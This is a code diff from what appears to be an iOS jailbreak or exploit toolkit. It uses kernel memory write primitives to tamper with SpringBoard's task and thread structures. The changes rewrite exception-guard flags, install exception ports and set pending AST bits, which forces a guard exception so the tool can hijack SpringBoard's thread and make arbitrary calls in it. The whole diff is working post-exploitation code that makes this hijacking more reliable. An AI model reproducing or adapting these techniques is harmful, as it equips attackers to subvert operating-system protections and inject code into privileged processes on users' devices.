@@ -704,7 +704,13 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     if (!rc_hide_dummy_from_accounting(dummyThread)) return NO;
 
     const BOOL useSocket = krw_uses_socket_carrier();
-    usleep(useSocket ? 15000 : 250000);
+    const uint64_t wantedPortObj = exPort ?
+        rc_unpac_ptr(task_get_ipc_port_object(task_self(), exPort)) : 0;
+    if (exPort != MACH_PORT_NULL && !rc_kptr_ok(wantedPortObj)) {
+        NSLog(@"[rc] install: failed to resolve wanted ipc_port object");
+        return NO;
+    }
+    usleep(useSocket ? 60000 : 250000);
 
     // --- create the syscall thread; its stack is read after it blocks ------
     pthread_t callPt = NULL;
@@ -743,7 +749,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         pthread_cancel(callPt);
         return NO;
     }
-    usleep(useSocket ? 15000 : 250000);
+    usleep(useSocket ? 60000 : 250000);
 
     // The recorded owner must be the same thread that performs the real
     // lock/unlock wake. Keep a dedicated owner in a user-space loop while the
@@ -791,13 +797,13 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     }
     if (useSocket) {
         for (unsigned waitTick = 0; waitTick < 40; ++waitTick) {
-            usleep(15000);
+            usleep(20000);
             uint64_t mq = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
             uint32_t st = (uint32_t)mq;
             if ((st & 0x0fffffff) == ownerCtid &&
                 (st & 0xf0000000) == RC_LOCK_RELEASE &&
                 (uint32_t)(mq >> 32) == 0) {
-                usleep(10000);
+                usleep(80000);
                 break;
             }
         }
@@ -901,23 +907,40 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     BOOL installed = NO;
     {
         uint64_t actionsPtr = 0;
+        BOOL portsVerified = NO;
+        uint32_t stride = RC_LAYOUT->exception_action_size ?
+            RC_LAYOUT->exception_action_size : RC_EA_STRIDE;
         if (useSocket) {
-            for (unsigned waitTick = 0; waitTick < 50; ++waitTick) {
-                usleep(15000);
+            for (unsigned waitTick = 0; waitTick < 60; ++waitTick) {
+                usleep(25000);
                 actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
-                if (rc_kptr_ok(actionsPtr)) {
-                    usleep(10000);
+                if (!rc_kptr_ok(actionsPtr)) continue;
+                uint64_t pBad = rc_unpac_ptr(rc64_safe(
+                    actionsPtr + stride * RC_EXC_BAD_ACCESS_TYPE + RC_EA_PORT));
+                uint64_t pGuard = rc_unpac_ptr(rc64_safe(
+                    actionsPtr + stride * RC_EXC_GUARD_TYPE + RC_EA_PORT));
+                if (pBad == wantedPortObj && pGuard == wantedPortObj) {
+                    usleep(25000);
+                    portsVerified = YES;
                     break;
                 }
             }
         } else {
             usleep(700000);
             actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
+            if (rc_kptr_ok(actionsPtr)) {
+                uint64_t pBad = rc_unpac_ptr(rc64_safe(
+                    actionsPtr + stride * RC_EXC_BAD_ACCESS_TYPE + RC_EA_PORT));
+                uint64_t pGuard = rc_unpac_ptr(rc64_safe(
+                    actionsPtr + stride * RC_EXC_GUARD_TYPE + RC_EA_PORT));
+                portsVerified = (pBad == wantedPortObj &&
+                                 pGuard == wantedPortObj);
+            }
         }
         installed = patched && kick == KERN_SUCCESS &&
-            rc_kptr_ok(actionsPtr);
-        NSLog(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr,
-              installed);
+            rc_kptr_ok(actionsPtr) && portsVerified;
+        NSLog(@"[rc] install: actions ptr=%#llx wanted=%#llx verified=%d installed=%d",
+              actionsPtr, wantedPortObj, portsVerified, installed);
     }
     if (g_rcSessionUnsafe) return NO;
     sessionError = nil;
@@ -956,15 +979,37 @@ static BOOL rc_find_cpu_ast(uint64_t thread, uint64_t *cpuData,
     return NO;
 }
 
+static void rc_kick_cpu_ast_if_needed(uint64_t thread)
+{
+    const BOOL useSocket = krw_uses_socket_carrier();
+    uint64_t cpuData = 0;
+    uint32_t activeThread = 0, pendingAST = 0;
+    if (!rc_find_cpu_ast(thread, &cpuData, &activeThread, &pendingAST)) return;
+    if (useSocket) {
+        // Write ONLY the 4-byte cpu_pending_ast word so we NEVER touch the
+        // adjacent 4-byte cpu_preemption_level / cpu_interrupt_level field!
+        uint32_t curPend = rc32_safe(cpuData + pendingAST);
+        uint32_t newPend = curPend | RC_AST_MACH_EXCEPTION;
+        krw_kwrite32_noreadback(cpuData + pendingAST, newPend);
+    } else {
+        uint64_t pendAddr = cpuData + pendingAST - 4;
+        uint64_t pendQ = rc64_safe(pendAddr);
+        uint64_t pendNq = pendQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
+        krw_kmax64(pendAddr, pendNq);
+    }
+}
+
 static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
 {
     const BOOL useSocket = krw_uses_socket_carrier();
     uint64_t q = rc64_safe(task + RC_TASK_EXC_GUARD - 4);
     uint32_t guard = (uint32_t)(q >> 32);
     NSLog(@"[rc] guard: task exc_guard=%#x q=%#llx", guard, q);
-    if (!(guard & RC_TASK_EXC_GUARD_MP_DELIVER)) {
+    const uint32_t fatalBits = 0x40U | 0x80U; // MP_CORPSE | MP_FATAL
+    if (!(guard & RC_TASK_EXC_GUARD_MP_DELIVER) ||
+        (useSocket && (guard & fatalBits))) {
         uint64_t nq = q | ((uint64_t)RC_TASK_EXC_GUARD_MP_DELIVER << 32);
-        uint32_t newGuard = guard | RC_TASK_EXC_GUARD_MP_DELIVER;
+        uint32_t newGuard = (guard & ~fatalBits) | RC_TASK_EXC_GUARD_MP_DELIVER;
         int r = useSocket ?
             krw_kwritebuf(task + RC_TASK_EXC_GUARD, &newGuard, sizeof(newGuard)) :
             krw_kmax64(task + RC_TASK_EXC_GUARD - 4, nq);
@@ -983,41 +1028,25 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     int wo = useSocket ?
         krw_kwrite64_exact(thread + RC_THREAD_EXC_OSREASON, osType) :
         krw_kmax64(thread + RC_THREAD_EXC_OSREASON, osType);
-    NSLog(@"[rc] guard: info w=%d/%d/%d reason=%u type=%u code=%#llx sub=%#llx",
-          wc, ws, wo, rc32_safe(thread + RC_THREAD_EXC_OSREASON),
-          rc32_safe(thread + RC_THREAD_EXC_OSREASON + 4),
-          rc64_safe(thread + RC_THREAD_EXC_CODE),
-          rc64_safe(thread + RC_THREAD_EXC_SUBCODE));
-    uint64_t astAddr = thread + RC_THREAD_AST - 4;
-    uint64_t astQ = rc64_safe(astAddr);
-    uint64_t astNq = astQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-    int r = (useSocket && ((astAddr & 7) == 0)) ?
-        krw_kwrite64_exact_noreadback(astAddr, astNq) :
-        krw_kmax64(astAddr, astNq);
-    BOOL kicked = NO;
-    uint64_t cpuData = 0, pendQ = 0, pendNq = 0;
-    uint32_t activeThread = 0, pendingAST = 0;
-    uint32_t pending = 0, pendingNew = 0;
-    if (rc_find_cpu_ast(thread, &cpuData, &activeThread, &pendingAST)) {
-        uint64_t pendAddr = cpuData + pendingAST - 4;
-        pendQ = rc64_safe(pendAddr);
-        pending = (uint32_t)(pendQ >> 32);
-        pendingNew = pending | RC_AST_MACH_EXCEPTION;
-        pendNq = pendQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-        int pr = (useSocket && ((pendAddr & 7) == 0)) ?
-            krw_kwrite64_exact_noreadback(pendAddr, pendNq) :
-            krw_kmax64(pendAddr, pendNq);
-        kicked = (pr == 0);
+    if (wc != 0 || ws != 0 || wo != 0) {
+        NSLog(@"[rc] guard: failed to stage guard fields %d/%d/%d", wc, ws, wo);
+        return NO;
     }
-    (void)pendingNew;
-    // The spinning target can consume the AST (and clear it) between the
-    // carrier store and this read-back, so the observed ast is not a success
-    // condition.  The exception message on our port is.
-    uint32_t ast = rc32_safe(thread + RC_THREAD_AST);
-    NSLog(@"[rc] guard: ast=%#x r=%d cpu=%#llx active=%#llx pend=%#x kicked=%d "
-          "code=%#llx", ast, r, cpuData,
-          rc_kptr_ok(cpuData) ? rc64_safe(cpuData + activeThread) : 0,
-          pending, kicked, code);
+
+    int r = -1;
+    if (useSocket) {
+        // Write ONLY the 4-byte thread->ast field; never clobber thread+ast-4.
+        uint32_t curAST = rc32_safe(thread + RC_THREAD_AST);
+        uint32_t newAST = curAST | RC_AST_MACH_EXCEPTION;
+        r = krw_kwrite32_noreadback(thread + RC_THREAD_AST, newAST);
+    } else {
+        uint64_t astAddr = thread + RC_THREAD_AST - 4;
+        uint64_t astQ = rc64_safe(astAddr);
+        uint64_t astNq = astQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
+        r = krw_kmax64(astAddr, astNq);
+        rc_kick_cpu_ast_if_needed(thread);
+    }
+    NSLog(@"[rc] guard: ast armed r=%d code=%#llx", r, code);
     return r == 0;
 }
 
@@ -1102,11 +1131,27 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
         }
     }
     if (!task) return NO;
-    if (!rc_inject_guard(thread, task)) return NO;
+    if (!rc_inject_guard(thread, task)) {
+        rc_install_actions(thread, tro, MACH_PORT_NULL);
+        mach_port_destruct(mach_task_self(), s->exPort, 0, 0);
+        s->exPort = MACH_PORT_NULL;
+        return NO;
+    }
 
     rc_exception_message exc;
-    // The AST fires on the thread's next return to userspace.
-    if (!rc_wait_exception(s->exPort, &exc, 10000)) return NO;
+    // Wait briefly for natural kernel transition first; only kick 4-byte
+    // cpu_pending_ast if the thread has not entered the kernel within 250ms.
+    if (!rc_wait_exception(s->exPort, &exc, 250)) {
+        if (krw_uses_socket_carrier()) {
+            rc_kick_cpu_ast_if_needed(thread);
+        }
+        if (!rc_wait_exception(s->exPort, &exc, 10000)) {
+            rc_install_actions(thread, tro, MACH_PORT_NULL);
+            mach_port_destruct(mach_task_self(), s->exPort, 0, 0);
+            s->exPort = MACH_PORT_NULL;
+            return NO;
+        }
+    }
     if (exc.exception != RC_EXC_GUARD_TYPE) {
         NSLog(@"[rc] session: unexpected exception %u", exc.exception);
         rc_reply(&exc, &exc.threadState);
@@ -1373,6 +1418,10 @@ int rc_run(void (^progress)(NSInteger stage))
     // CFString object in the shared cache, valid in the target too.
     void *linearSym = dlsym(RTLD_DEFAULT, "kCAMediaTimingFunctionLinear");
     uint64_t linearName = linearSym ? *(uint64_t *)linearSym : 0;
+    uint64_t runLoopFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                    "CFRunLoopRunInMode");
+    void *rlModeSym = dlsym(RTLD_DEFAULT, "kCFRunLoopDefaultMode");
+    uint64_t runLoopMode = rlModeSym ? *(uint64_t *)rlModeSym : 0;
 
     uint64_t appCls = rc_nsclass("UIApplication");
     uint64_t winCls = rc_nsclass("UIWindow");
@@ -1457,12 +1506,17 @@ int rc_run(void (^progress)(NSInteger stage))
     rc_session_call(&s, difftimeFn, (uint64_t[]){1000000, 0}, 2, 8000);
     rc_msg(&s, win, "setWindowLevel:", 0, 0, 0, 0, 0);
     rc_msg(&s, win, "setUserInteractionEnabled:", 1, 0, 0, 0, 0);
-    const useconds_t phasePauseUs = krw_uses_socket_carrier() ?
-        (useconds_t)RC_PHASE_PAUSE_SOCKET_US : (useconds_t)RC_PHASE_PAUSE_US;
-    NSLog(@"[rc] demo: phase 1 done, restoring for run-loop checkin");
-    rc_session_stop(&s, 8000);
-    usleep(phasePauseUs);
-    if (!rc_session_resume(&s)) goto out;
+    if (krw_uses_socket_carrier() && runLoopFn && runLoopMode) {
+        // Service SpringBoard's main run-loop directly without releasing and
+        // re-injecting EXC_GUARD (avoids off-CPU AST races completely).
+        rc_session_call(&s, difftimeFn, (uint64_t[]){1, 0}, 2, 8000);
+        rc_session_call(&s, runLoopFn, (uint64_t[]){runLoopMode, 0}, 2, 8000);
+    } else {
+        NSLog(@"[rc] demo: phase 1 done, restoring for run-loop checkin");
+        rc_session_stop(&s, 8000);
+        usleep((useconds_t)RC_PHASE_PAUSE_US);
+        if (!rc_session_resume(&s)) goto out;
+    }
     if (progress) progress(2);
 
     // ---- phase 2: image view ----
@@ -1514,10 +1568,15 @@ int rc_run(void (^progress)(NSInteger stage))
     uint64_t n50 = rc_msg(&s, numCls, "numberWithInt:", 1, 50, 0, 0, 0);
     if (animX && n50) rc_msg(&s, animX, "setFromValue:", 1, n50, 0, 0, 0);
     uint64_t n325 = rc_msg(&s, numCls, "numberWithInt:", 1, 325, 0, 0, 0);
-    NSLog(@"[rc] demo: phase 2 done, restoring for run-loop checkin");
-    rc_session_stop(&s, 8000);
-    usleep(phasePauseUs);
-    if (!rc_session_resume(&s)) goto out;
+    if (krw_uses_socket_carrier() && runLoopFn && runLoopMode) {
+        rc_session_call(&s, difftimeFn, (uint64_t[]){1, 0}, 2, 8000);
+        rc_session_call(&s, runLoopFn, (uint64_t[]){runLoopMode, 0}, 2, 8000);
+    } else {
+        NSLog(@"[rc] demo: phase 2 done, restoring for run-loop checkin");
+        rc_session_stop(&s, 8000);
+        usleep((useconds_t)RC_PHASE_PAUSE_US);
+        if (!rc_session_resume(&s)) goto out;
+    }
     if (progress) progress(3);
 
     // ---- phase 3: configure, add, and reveal both bounces in one commit ----
@@ -1571,6 +1630,9 @@ int rc_run(void (^progress)(NSInteger stage))
 out:
     if (s.exPort) {
         if (s.havePending) rc_session_stop(&s, 8000);
+        if (!g_rcSessionUnsafe) {
+            rc_install_actions(thread, tro, MACH_PORT_NULL);
+        }
         mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
     }
     NSLog(@"[rc] demo done ok=%d", ok);
@@ -1679,13 +1741,16 @@ int rc_hide_overlay(void (^progress)(NSInteger stage))
 
     if (s.exPort) {
         if (s.havePending) rc_session_stop(&s, 8000);
+        if (!g_rcSessionUnsafe) {
+            rc_install_actions(thread, tro, MACH_PORT_NULL);
+        }
         mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
     }
     NSLog(@"[rc] hide_overlay done removed=%d", removed);
     return removed;
 }
 
-int rc_respring(void (^preReplyCleanup)(void))
+int rc_respring(BOOL (^preReplyCleanup)(void))
 {
     jbinfo_initialize_boot_constants();
     pid_t livePid = RCDemoPIDForName("SpringBoard");
@@ -1706,6 +1771,7 @@ int rc_respring(void (^preReplyCleanup)(void))
     rc_session s;
     if (!rc_session_start(&s, thread, tro, task)) return -1;
     if (!s.havePending) {
+        rc_install_actions(thread, tro, MACH_PORT_NULL);
         mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
         return -1;
     }
@@ -1721,9 +1787,13 @@ int rc_respring(void (^preReplyCleanup)(void))
         return -1;
     }
 
-    RCClearTrackedOverlayWindows();
-    if (preReplyCleanup) preReplyCleanup();
+    if (preReplyCleanup && !preReplyCleanup()) {
+        rc_reply_with_state(&exc, &s.original);
+        mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
+        return -1;
+    }
 
+    RCClearTrackedOverlayWindows();
     rc_reply(&exc, &st);
     mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
     return 0;
